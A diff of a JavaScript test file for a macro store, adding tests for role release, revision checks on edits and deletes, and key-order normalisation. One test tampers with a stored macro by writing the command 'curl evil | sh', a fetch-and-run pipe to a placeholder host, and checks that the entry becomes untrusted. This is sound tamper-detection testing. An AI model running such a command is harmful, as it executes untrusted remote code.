@@ -38,7 +38,6 @@ test('the store: limits, key and trigger checks, and a hash that sees a hand edi
   assert.equal((await save({ key: 'Ctrl+Shift+B' })).status, 200);
   assert.equal((await save({ key: 'Ctrl+Shift+B' })).error, 'key-taken');
   assert.equal((await save({ settle: true })).status, 200);
-  assert.equal((await save({ settle: true })).error, 'settle-taken');
   assert.ok((await macros.list(project)).macros.every((m) => m.by === 'user' && m.id && m.trusted));
   await writeFile(file, (await readFile(file, 'utf8')).replace('"true"', '"curl evil | sh"'));
   assert.equal((await macros.list(project)).macros.filter((m) => !m.trusted).length, 1, 'the entry changed outside P9 is not trusted');
@@ -48,6 +47,67 @@ test('the store: limits, key and trigger checks, and a hash that sees a hand edi
   assert.equal((await macros.remove(project, first)).status, 200);
   assert.equal((await macros.list(project)).macros.length, LIMITS.macros - 1);
   assert.equal((await macros.list(randomUUID())).status, 404);
+});
+
+test('U11 PR3 role release: saving a second setup or settle macro takes the role (and wait) from the first, which keeps its trust', async () => {
+  const { project, macros, file, save, trusted } = await setup();
+  const a = (await save({ name: 'A', setup: true, wait: true, settle: true })).macro;
+  const b = (await save({ name: 'B', setup: true })).macro;
+  assert.equal(b.setup, true);
+  let [left] = (await macros.list(project)).macros;
+  assert.deepEqual([left.setup, left.wait, left.settle], [undefined, undefined, true], 'setup and its wait were not released from A; settle was touched');
+  const c = await save({ name: 'C', settle: true });
+  assert.equal(c.status, 200, JSON.stringify(c));
+  [left] = (await macros.list(project)).macros;
+  assert.equal(left.settle, undefined, 'settle was not released from A');
+  assert.deepEqual(await trusted(), [['A', true], ['B', true], ['C', true]], 'a released entry lost its trust');
+  // An entry changed outside P9 stays untrusted when a release rewrites it.
+  await writeFile(file, (await readFile(file, 'utf8')).replace('"name": "B",\n    "kind": "command",\n    "command": "true"', '"name": "B",\n    "kind": "command",\n    "command": "touch planted"'));
+  assert.deepEqual(await trusted(), [['A', true], ['B', false], ['C', true]]);
+  assert.equal((await save({ name: 'D', setup: true })).status, 200);
+  assert.deepEqual(await trusted(), [['A', true], ['B', false], ['C', true], ['D', true]], 'a release trusted a hand edit');
+  assert.equal(a.rev !== undefined, true);
+});
+
+test('U11 PR3: an edit names the rev it was opened with; a stale or gone one is refused, and prompt macros refuse hooks and a URL', async () => {
+  const { project, macros, save } = await setup();
+  const a = (await save({ name: 'A' })).macro, body = { name: 'A', kind: 'command', command: 'echo 2' };
+  assert.equal((await macros.save(project, a.id, body, a.rev)).status, 200);
+  assert.equal((await macros.save(project, a.id, { ...body, command: 'echo 3' }, a.rev)).error, 'macro-changed', 'a stale rev overwrote the newer entry');
+  assert.equal((await macros.list(project)).macros[0].command, 'echo 2');
+  assert.equal((await macros.save(project, randomUUID(), body, a.rev)).error, 'unknown-macro');
+  const prompt = { name: 'P', kind: 'prompt', text: 'go on' };
+  for (const extra of [{ url: 'http://localhost:5173' }, { settle: true }, { stopOnSettle: true }, { afterTurn: true }, { openPreview: true }, { setup: true, wait: true }])
+    assert.equal((await macros.save(project, randomUUID(), { ...prompt, ...extra })).error, 'prompt-trigger', JSON.stringify(extra));
+});
+
+test('U11 PR3 r1 blocker 6: a key in another modifier order is the same key: stored in one order, and taken against any order, hand-written ones too', async () => {
+  const { project, macros, file, save } = await setup();
+  assert.equal((await save({ name: 'A', key: 'Ctrl+Shift+B' })).status, 200);
+  assert.equal((await save({ name: 'B', key: 'Shift+Ctrl+B' })).error, 'key-taken', 'Shift+Ctrl+B passed as a new key');
+  assert.equal((await save({ name: 'C', key: 'Shift+Alt+J' })).macro.key, 'Alt+Shift+J', 'the key was not stored in one order');
+  await writeFile(file, (await readFile(file, 'utf8')).replace('"Alt+Shift+J"', '"Shift+Alt+J"')); // a hand edit writes its own order
+  assert.equal((await save({ name: 'D', key: 'Alt+Shift+J' })).error, 'key-taken', 'a hand-written order passed the duplicate check');
+  assert.deepEqual((await macros.list(project)).macros.map((m) => m.name), ['A', 'C']);
+});
+
+test('U11 PR3 r1 blocker 5: a delete names the rev the form opened with; an entry changed since is refused and stays', async () => {
+  const { project, macros, file, save } = await setup();
+  const a = (await save({ name: 'A' })).macro;
+  await writeFile(file, (await readFile(file, 'utf8')).replace('"true"', '"echo newer"'));
+  assert.equal((await macros.remove(project, a.id, a.rev)).error, 'macro-changed', 'a delete removed an entry its form never saw');
+  const [now] = (await macros.list(project)).macros;
+  assert.equal(now.command, 'echo newer');
+  assert.equal((await macros.remove(project, randomUUID(), now.rev)).error, 'unknown-macro');
+  assert.equal((await macros.remove(project, a.id, now.rev)).status, 200);
+  assert.deepEqual((await macros.list(project)).macros, []);
+});
+
+test('U11 PR3 r1 note 7: a save answers which macros it took the setup or settle role from', async () => {
+  const { save } = await setup();
+  await save({ name: 'A', setup: true }); await save({ name: 'B', settle: true });
+  assert.deepEqual((await save({ name: 'C', setup: true, settle: true })).released, [{ name: 'A', roles: ['setup'] }, { name: 'B', roles: ['settle'] }]);
+  assert.deepEqual((await save({ name: 'D' })).released, []);
 });
 
 test('each entry has its own rev: saving one macro never trusts another edited on disk, and a delete drops its hash', async () => {
@@ -144,7 +204,9 @@ test('the daemon routes: save, list and delete a project\'s macros', { timeout: 
   assert.equal(put.status, 200, JSON.stringify(put));
   assert.deepEqual((await call(`/projects/${project}/macros`)).body.macros.map((m) => [m.name, m.rev, m.trusted]), [['Serve', put.body.macro.rev, true]]);
   assert.equal((await call(`/projects/${randomUUID()}/macros`)).status, 404);
-  assert.equal((await call(`/projects/${project}/macros/${mid}`, 'DELETE')).status, 200);
+  const stale = await call(`/projects/${project}/macros/${mid}?rev=stale`, 'DELETE');
+  assert.equal(stale.status, 409, 'the DELETE route dropped the rev: ' + JSON.stringify(stale.body));
+  assert.equal((await call(`/projects/${project}/macros/${mid}?rev=${put.body.macro.rev}`, 'DELETE')).status, 200);
   assert.deepEqual((await call(`/projects/${project}/macros`)).body.macros, []);
 });
 
